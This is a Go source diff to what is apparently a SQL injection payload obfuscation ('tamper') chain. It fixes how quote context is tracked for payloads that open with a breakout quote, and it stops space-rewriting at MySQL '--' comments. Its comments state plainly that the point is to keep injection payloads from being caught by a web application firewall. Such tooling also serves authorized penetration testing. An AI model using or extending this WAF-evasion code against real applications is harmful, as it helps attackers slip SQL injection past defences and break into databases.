@@ -99,12 +99,33 @@ func (c *Chain) Apply(payload string) string {
 // helpers
 // ---------------------------------------------------------------------------
 
-// quoteAware walks s and calls fn for every rune index that is NOT inside a
+// initialQuoteState reports the string-literal context a payload *starts* in.
+//
+// A payload is spliced into a value the application already quoted, so one that
+// carries a breakout quote begins inside that literal and its first quote
+// leaves it. Starting from "not in a string" inverts every region: the SQL
+// after the breakout is mistaken for string data, every tamper skips it, and
+// the untouched payload walks into the WAF it was meant to evade.
+func initialQuoteState(s string) (inSingle, inDouble bool) {
+	// Only a payload that *opens* with a quote is breaking out of the
+	// application's literal. A quote appearing later (" AND name='john doe'")
+	// opens a literal of the payload's own and must still be protected.
+	t := strings.TrimLeft(s, " \t")
+	if strings.HasPrefix(t, "'") {
+		return true, false
+	}
+	if strings.HasPrefix(t, `"`) {
+		return false, true
+	}
+	return false, false
+}
+
+// quoteAware walks s and calls fn for every byte index that is NOT inside a
 // single/double quoted SQL string literal and NOT part of a %XX escape.
 // fn returns the replacement for that byte; returning "" keeps the original.
 func quoteAware(s string, fn func(i int, b byte) string) string {
 	var sb strings.Builder
-	inSingle, inDouble := false, false
+	inSingle, inDouble := initialQuoteState(s)
 	for i := 0; i < len(s); i++ {
 		b := s[i]
 		switch {
@@ -143,8 +164,17 @@ func isHex(b byte) bool {
 // replaceSpaces swaps every space outside a quoted literal for repl.
 // repl is a function so callers can randomise per occurrence.
 func replaceSpaces(s string, repl func() string) string {
-	return quoteAware(s, func(_ int, b byte) string {
-		if b == ' ' {
+	// Stop at a "--" comment introducer. MySQL only treats "--" as a comment
+	// when real whitespace follows it, so rewriting that space to /**/ revives
+	// the commented-out tail as SQL ("--/**/wXyW" parses wXyW as a column and
+	// the query dies). Everything past it is comment text, so there is nothing
+	// to disguise anyway.
+	cut := len(s)
+	if i := strings.Index(s, "--"); i >= 0 {
+		cut = i
+	}
+	return quoteAware(s, func(i int, b byte) string {
+		if b == ' ' && i < cut {
 			return repl()
 		}
 		return ""
@@ -231,8 +261,15 @@ func isWordByte(b byte) bool {
 	return b == '_' || (b >= '0' && b <= '9') || (b >= 'a' && b <= 'z') || (b >= 'A' && b <= 'Z')
 }
 
+// insideQuotes reports whether pos falls inside a SQL string literal.
+//
+// A payload is spliced into a value the application already quoted, so when it
+// carries a breakout quote it *starts* inside that literal and the first quote
+// leaves it. Assuming the opposite inverts every region: the SQL after the
+// breakout looks like string data, tampering skips it, and the untouched
+// payload walks straight into the WAF it was supposed to evade.
 func insideQuotes(s string, pos int) bool {
-	inSingle, inDouble := false, false
+	inSingle, inDouble := initialQuoteState(s)
 	for i := 0; i < pos && i < len(s); i++ {
 		switch s[i] {
 		case '\'':
